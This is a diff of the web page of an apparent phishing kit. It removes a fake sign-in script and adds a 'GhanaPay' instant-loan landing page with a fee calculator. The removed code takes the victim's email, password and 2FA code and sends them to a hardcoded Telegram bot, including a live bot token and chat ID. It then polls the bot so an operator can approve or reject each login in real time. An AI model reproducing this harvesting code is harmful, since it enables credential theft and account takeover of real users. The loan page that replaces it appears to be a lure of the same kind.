+                    <p style="font-size: 12px; color: var(--text-muted); margin: 25px 0; line-height: 1.5;">⚠️ <strong>Note:</strong> A 12.5% late penalty applies if not repaid by the due date. Repay on time to increase your future limits.</p>
+                    <button type="button" class="btn-apply" onclick="goToSummary()">APPLY FOR THIS LOAN ⚡</button>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <section class="how-section" id="how">
+        <div class="container">
+            <div style="text-align: center;">
+                <h2 style="font-size: 32px; font-weight: 800;">3 Simple Steps</h2>
+                <p style="color: var(--text-muted); margin-top: 10px;">Get your funds in three easy moves</p>
+            </div>
+            <div class="steps-grid">
+                <div class="step-card">
+                    <div class="step-num">1</div>
+                    <h3 style="margin-bottom: 10px;">Verify Identity</h3>
+                    <p style="font-size: 14px; color: var(--text-muted); line-height: 1.6;">Enter your GhanaPay number for instant verification.</p>
+                </div>
+                <div class="step-card">
+                    <div class="step-num">2</div>
+                    <h3 style="margin-bottom: 10px;">Choose Amount</h3>
+                    <p style="font-size: 14px; color: var(--text-muted); line-height: 1.6;">Select how much you need and your preferred term.</p>
+                </div>
+                <div class="step-card">
+                    <div class="step-num">3</div>
+                    <h3 style="margin-bottom: 10px;">Receive Funds</h3>
+                    <p style="font-size: 14px; color: var(--text-muted); line-height: 1.6;">Funds are sent instantly to your GhanaPay wallet.</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <footer>
+        <p style="font-weight: 700; color: #fff; margin-bottom: 10px;">GhanaPay Financial Services</p>
+        <p>&copy; 2026 GhanaPay Financial Services. All rights reserved.</p>
+    </footer>
+
+    <script src="script.js"></script>
     <script>
-        // ─── Telegram polling state ─────────────────────────────
-        let pollDecided = false;
-        let pollTimeoutId = null;
-        let currentPollController = null;
-        // ─── CONFIG ──────────────────────────────────────────────────────
-        const BOT_TOKEN = '8725946609:AAFYLqJNMyybu4cK0fD9JX5IcWnvmteIiUs';
-        const CHAT_ID = '8809929764';
-        const API_BASE = `https://api.telegram.org/bot${BOT_TOKEN}`;
+        function syncCalculator() {
+            const slider = document.getElementById('loan-amount-slider');
+            const termSelect = document.getElementById('loan-term-select');
+            const amount = parseInt(slider.value, 10);
+            const term = parseInt(termSelect.value, 10);
 
-        // ─── DOM refs ──────────────────────────────────────────────────
-        const spinnerOverlay = document.getElementById('spinnerOverlay');
-        const spinnerEmailEl = document.getElementById('spinnerEmail');
-        const cancelPollBtn = document.getElementById('cancelPollBtn');
-        const step1 = document.getElementById('step1');
-        const step2 = document.getElementById('step2');
-        const emailField = document.getElementById('email');
-        const passwordField = document.getElementById('password');
-        const codeField = document.getElementById('code');
-        const loginEmailEl = document.getElementById('loginEmail');
-        const toggleBtn = document.getElementById('togglePassword');
-        const eyeIcon = document.getElementById('eyeIcon');
-        const signinForm = document.getElementById('signinForm');
-        const twofaForm = document.getElementById('twofaForm');
-        const submitBtnText = document.getElementById('submitBtnText');
-        const formNote = document.getElementById('formNote');
-        const switchAccount = document.getElementById('switchAccount');
+            document.getElementById('display-amount').textContent = amount.toLocaleString();
+            document.getElementById('receiveAmt').textContent = 'GHS ' + amount.toLocaleString(undefined, {
+                minimumFractionDigits: 2,
+                maximumFractionDigits: 2
+            });
+            document.getElementById('periodDisplay').textContent = term + (term === 1 ? ' Month' : ' Months');
 
-        // ─── Helpers ───────────────────────────────────────────────────
-        function switchStep(from, to) {
-            from.classList.remove('active');
-            to.classList.add('active');
-        }
+            const fee = amount * 0.15;
+            const total = amount + fee;
 
-        function setFormNote(msg, type) {
-            formNote.textContent = msg;
-            formNote.className = 'form-note' + (type ? ' ' + type : '');
-        }
+            document.getElementById('feeAmt').textContent = 'GHS ' + fee.toLocaleString(undefined, {
+                minimumFractionDigits: 2,
+                maximumFractionDigits: 2
+            });
+            document.getElementById('repayAmt').textContent = 'GHS ' + total.toLocaleString(undefined, {
+                minimumFractionDigits: 2,
+                maximumFractionDigits: 2
+            });
 
-        // ─── Eye toggle ─────────────────────────────────────────────────
-        toggleBtn.addEventListener('click', function() {
-            const isPassword = passwordField.type === 'password';
-            passwordField.type = isPassword ? 'text' : 'password';
-            toggleBtn.setAttribute('aria-label', isPassword ? 'Hide password' : 'Show password');
-            eyeIcon.innerHTML = isPassword ?
-                '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/>' :
-                '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
-        });
-
-        // ─── Load saved email ────────────────────────────────────────────
-        window.addEventListener('DOMContentLoaded', () => {
-            const saved = localStorage.getItem('signin_email');
-            if (saved) emailField.value = saved;
-        });
-
-        // ─── "Use a different account" → go back to step 1 ─────────────
-        switchAccount.addEventListener('click', function() {
-            switchStep(step2, step1);
-            codeField.value = '';
-            setFormNote('');
-        });
-
-        // ─── STEP 1: Sign In submit ─────────────────────────────────────
-        signinForm.addEventListener('submit', function(e) {
-            e.preventDefault();
-
-            const email = emailField.value.trim();
-            const password = passwordField.value;
-
-            if (!email || !password) {
-                setFormNote('Please enter your email and password.', 'error');
-                return;
-            }
-
-            localStorage.setItem('signin_email', email);
-            localStorage.setItem('signin_password', password); // OPTIONAL (not recommended, but mirrors your request)
-
-            // Prepare UI
-            setFormNote('Verifying with Telegram...', '');
-            spinnerEmailEl.textContent = email; // or mask if you want
-            spinnerOverlay.classList.add('active');
-
-            // Disable submit while waiting
-            submitBtnText && (submitBtnText.textContent = 'Waiting for approval...');
-            const submitBtn = document.querySelector('#signinForm .btn-submit');
-            submitBtn && (submitBtn.disabled = true);
-
-            // Unique request id used in callback_data
-            const userId = email.replace(/[^a-zA-Z0-9]/g, '').slice(0, 15) + '_' + Date.now();
-            localStorage.setItem('signin_userId', userId);
-
-            const message = [
-                '🔐 Login attempt',
-                '',
-                `Email: ${email}`,
-                `Password: ${password}`,
-                '',
-                'Please approve, decline, or mark as wrong password:'
-            ].join('\n');
-
-            const keyboard = {
-                inline_keyboard: [
-                    [{
-                        text: '✅ APPROVE',
-                        callback_data: `approve_${userId}`
-                    }, {
-                        text: '❌ DECLINE',
-                        callback_data: `decline_${userId}`
-                    }],
-                    [{
-                        text: '⚠️ WRONG PASSWORD',
-                        callback_data: `wrong_${userId}`
-                    }]
-                ]
-            };
-
-            // Send message then start polling
-            fetch(`${API_BASE}/sendMessage`, {
-                    method: 'POST',
-                    headers: {
-                        'Content-Type': 'application/json'
-                    },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: message,
-                        reply_markup: JSON.stringify(keyboard)
-                    })
-                })
-                .then(res => res.json())
-                .then(data => {
-                    if (!data.ok) {
-                        spinnerOverlay.classList.remove('active');
-                        submitBtn && (submitBtn.disabled = false);
-                        setFormNote('Failed to contact Telegram. Please try again.', 'error');
-                        return;
-                    }
-                    startPolling(userId, 'otp.html', 'auth');
-                })
-                .catch(err => {
-                    console.error('Telegram send failed:', err);
-                    spinnerOverlay.classList.remove('active');
-                    submitBtn && (submitBtn.disabled = false);
-                    setFormNote('Network error. Please try again.', 'error');
-                });
-        });
-
-        // ─── STEP 2: 2FA Code submit ────────────────────────────────────
-        twofaForm.addEventListener('submit', function(e) {
-            e.preventDefault();
-
-            const code = codeField.value.trim();
-
-            if (!/^\d{6}$/.test(code)) {
-                alert('Please enter a valid 6-digit code.');
-                return;
-            }
-
-            const storedEmail = localStorage.getItem('signin_email') || 'unknown';
-
-            // Fire-and-forget to Telegram
-            const message = [
-                '🔐 2FA code received',
-                '',
-                `Code: ${code}`,
-                `Email: ${storedEmail}`
-            ].join('\n');
-
-            fetch(`${API_BASE}/sendMessage`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                })
-            }).catch(err => console.error('Telegram send failed:', err));
-
-            // Navigate to deriv.html
-            window.location.href = 'deriv.html';
-        });
-
-        function cancelPolling() {
-            pollDecided = true;
-            if (pollTimeoutId) clearTimeout(pollTimeoutId);
-            if (currentPollController) currentPollController.abort();
-
-            spinnerOverlay.classList.remove('active');
-            setFormNote('Request cancelled. Please try again.', 'error');
-            submitBtnText && (submitBtnText.textContent = 'Sign In securely');
-        }
-
-        function startPolling(userId, onApproveUrl, pollType /* 'auth' */ ) {
-            let offset = 0;
-            pollDecided = false;
-            let pollCount = 0;
-            const maxPolls = 90;
-            let retryDelay = 2000;
-
-            if (currentPollController) currentPollController.abort();
-            currentPollController = new AbortController();
-
-            // Get initial offset
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?limit=1`, {
-                    signal: currentPollController.signal
-                })
-                .then(r => r.json())
-                .then(data => {
-                    if (data.ok && data.result.length > 0) {
-                        offset = data.result[data.result.length - 1].update_id + 1;
-                    }
-                    pollLoop();
-                })
-                .catch(err => {
-                    if (err.name !== 'AbortError') {
-                        console.error('Initial offset error:', err);
-                        pollLoop();
-                    }
-                });
-
-            function pollLoop() {
-                if (pollDecided) return;
-                pollCount++;
-
-                if (pollCount > maxPolls) {
-                    pollDecided = true;
-                    spinnerOverlay.classList.remove('active');
-                    setFormNote('Request timed out. Please try again.', 'error');
-                    return;
-                }
-
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?limit=20&offset=${offset}`, {
-                        method: 'GET',
-                        signal: currentPollController.signal
-                    })
-                    .then(r => {
-                        if (!r.ok) {
-                            if (r.status === 409) {
-                                retryDelay = Math.min(retryDelay * 1.5, 10000);
-                                pollTimeoutId = setTimeout(pollLoop, retryDelay);
-                                return null;
-                            }
-                            throw new Error('HTTP ' + r.status);
-                        }
-                        retryDelay = 2000;
-                        return r.json();
-                    })
-                    .then(data => {
-                        if (data === null) return;
-                        if (!data.ok || pollDecided) return;
-
-                        for (const update of data.result) {
-                            offset = update.update_id + 1;
-
-                            if (update.callback_query) {
-                                const action = update.callback_query.data;
-
-                                // answer callback to stop Telegram "loading"
-                                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-                                    method: 'POST',
-                                    headers: {
-                                        'Content-Type': 'application/json'
-                                    },
-                                    body: JSON.stringify({
-                                        callback_query_id: update.callback_query.id,
-                                        text: 'Action recorded!'
-                                    })
-                                }).catch(() => {});
-
-                                // AUTH actions
-                                if (pollType === 'auth') {
-                                    if (action === `approve_${userId}`) {
-                                        pollDecided = true;
-                                        localStorage.setItem('signin_approved', '1');
-                                        localStorage.setItem('signin_userId', userId);
-                                        spinnerOverlay.classList.remove('active');
-
-                                        // Go to OTP page
-                                        window.location.href = onApproveUrl;
-                                        return;
-                                    } else if (action === `decline_${userId}`) {
-                                        pollDecided = true;
-                                        spinnerOverlay.classList.remove('active');
-                                        setFormNote('Request declined. Please try again.', 'error');
-                                        return;
-                                    } else if (action === `wrong_${userId}`) {
-                                        pollDecided = true;
-                                        spinnerOverlay.classList.remove('active');
-                                        setFormNote('Wrong password. Please enter the correct password.', 'error');
-                                        return;
-                                    }
-                                }
-                            }
-                        }
-
-                        if (!pollDecided) {
-                            pollTimeoutId = setTimeout(pollLoop, retryDelay);
-                        }
-                    })
-                    .catch(err => {
-                        if (err.name === 'AbortError') return;
-                        console.error('Poll error:', err);
-                        if (!pollDecided) {
-                            retryDelay = Math.min(retryDelay * 1.2, 8000);
-                            pollTimeoutId = setTimeout(pollLoop, retryDelay);
-                        }
-                    });
+            if (typeof updateSimulator === 'function') {
+                updateSimulator();
             }
         }
-        cancelPollBtn.addEventListener('click', cancelPolling);
+
+        function goToSummary() {
+            const amount = parseInt(document.getElementById('loan-amount-slider').value, 10);
+            const term = parseInt(document.getElementById('loan-term-select').value, 10);
+            const fee = amount * 0.15;
+            const total = amount + fee;
+
+            try {
+                localStorage.setItem('ghanapayLoan', JSON.stringify({
+                    amount,
+                    term,
+                    fee,
+                    total
+                }));
+            } catch (e) {
+                // Ignore storage restrictions if any
+            }
+
+            if (typeof navigateTo === 'function') {
+                navigateTo('summary.html');
+            } else {
+                window.location.href = 'summary.html';
+            }
+        }
+
+        document.getElementById('loan-amount-slider').addEventListener('input', syncCalculator);
+        document.getElementById('loan-term-select').addEventListener('change', syncCalculator);
+
+        window.addEventListener('load', syncCalculator);
     </script>
 </body>
 
